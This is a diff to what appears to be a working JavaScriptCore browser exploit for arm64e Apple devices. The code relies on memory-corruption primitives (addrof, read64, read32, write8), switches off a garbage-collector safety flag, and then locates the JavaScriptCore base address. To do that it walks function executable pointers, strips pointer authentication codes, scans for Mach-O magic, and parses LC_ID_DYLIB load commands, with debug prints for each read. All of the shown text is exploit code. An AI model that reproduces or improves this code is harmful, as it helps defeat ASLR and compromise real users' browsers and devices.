@@ -8916,20 +8916,50 @@ async function _aarw_main() {
           };
           write8(isSafeToCollect, 0n);
           print("after gc disable");
-          const executable = read64(addrof(parseFloat) + 0x18n);
-          globalFuncParseFloat = read64(executable + 0x28n).noPAC();
-          const jsc_base = (function() {
-              let jsc_base = globalFuncParseFloat & ~0xfffn;
-
-              while (1) {
-                  read64_biguint64arr[1] = jsc_base;
-                  if (read64_str.charCodeAt(0) == 0xfacf && read64_str.charCodeAt(1) == 0xfeed) {
-                      return jsc_base;
-                  }
-                  jsc_base -= 0x1000n;
+                              /* v64-jsclookup: fixed offset ladder, one print per read */
+          const _DELTA = 0x3ec8bcn;
+          const _okp = (v) => { const n = v & 0x7fffffffffn; return n >= 0x100000000n && n < 0x10000000000n; };
+          let jsc_base = 0n;
+          {
+            const _fn = addrof(parseFloat);
+            print('v64: fn=0x' + _fn.toString(16));
+            const _exs = [];
+            for (const _o of [0x10, 0x18, 0x20]) {
+              let _v = 0n; try { _v = read64(_fn + _o); } catch (e) { print('v64: fn+' + _o.toString(16) + ' ERR'); continue; }
+              print('v64: fn+' + _o.toString(16) + '=0x' + _v.toString(16));
+              if (_okp(_v) && (_v & 3n) === 0n) _exs.push(_v);
+            }
+            for (let _i = 0; _i < _exs.length && !jsc_base; _i++) {
+              const _ex = _exs[_i];
+              for (const _p of [0x20, 0x28, 0x30, 0x38]) {
+                if (jsc_base) break;
+                let _cp = 0n; try { _cp = read64(_ex + _p); } catch (e) { print('v64: ex+' + _p.toString(16) + ' ERR'); continue; }
+                print('v64: ex+' + _p.toString(16) + '=0x' + _cp.toString(16));
+                if (!_okp(_cp) || (_cp & 3n) !== 0n) continue;
+                const _b = (_cp - _DELTA) & ~0xfffn;
+                let _m = 0; try { _m = Number(read32(_b)); } catch (e) { print('v64: b=0x' + _b.toString(16) + ' ERR'); continue; }
+                if (_m !== 0xfeedfacf) { print('v64: b=0x' + _b.toString(16) + ' magic=0x' + _m.toString(16)); continue; }
+                let _id = ''; try { _id = _dylibId(_b) || ''; } catch (e) {}
+                print('v64: b=0x' + _b.toString(16) + ' MAGIC id=' + _id);
+                if (_id.indexOf('JavaScriptCore') < 0) continue;
+                globalFuncParseFloat = _cp;
+                jsc_base = _b;
+                print('v64: MATCH cp=0x' + _cp.toString(16) + ' base=0x' + _b.toString(16));
               }
-          })();
-          print("jsc_base now: " + jsc_base.hex());
+            }
+            if (!jsc_base) {
+              const _ex0 = read64(_fn + 0x18n);
+              globalFuncParseFloat = read64(_ex0 + 0x28n).noPAC();
+              jsc_base = globalFuncParseFloat & ~0xfffn;
+              while (jsc_base > 0x100000000n) {
+                let _m = 0; try { _m = Number(read32(jsc_base)); } catch (e) { _m = 0; }
+                if (_m === 0xfeedfacf) break;
+                jsc_base -= 0x1000n;
+              }
+              let _idf = ''; try { _idf = _dylibId(jsc_base); } catch (e) {}
+              print('v64: fallback base=0x' + jsc_base.toString(16) + ' id=' + _idf);
+            }
+          }print("jsc_base now: " + jsc_base.hex());
           function parse_adrp(addr) {
               const x = Number(read32(addr));
               const immhi = x >> 5 & (1 << 23 - 5 + 1) - 1;
@@ -9327,7 +9357,24 @@ const device_chipset = {
 
 
 
-          // v58-ptrfix: rebuild a VA from an arm64e signed pointer. The high word is
+          // v63: LC_ID_DYLIB reader
+function _dylibId(base) {
+  const n = Number(read32(base + 0x10n));
+  let p = base + 0x20n;
+  for (let i = 0; i < n && i < 64; i++) {
+    const cmd = Number(read32(p));
+    const size = Number(read32(p + 4n));
+    if (size < 8) break;
+    if (cmd === 0xd) {
+      let s = '';
+      for (let c = 0; c < 96; c++) { const ch = Number(read32(p + 0x18n + BigInt(c))) & 0xff; if (!ch) break; s += String.fromCharCode(ch); }
+      return s;
+    }
+    p += BigInt(size);
+  }
+  return '';
+}
+// v58-ptrfix: rebuild a VA from an arm64e signed pointer. The high word is
 // recovered by candidate enumeration and proven with a Mach-O header plus an
 // LC_ID_DYLIB name match, instead of being assumed.
 function __ptrFix(raw, wantName, off, hint) {
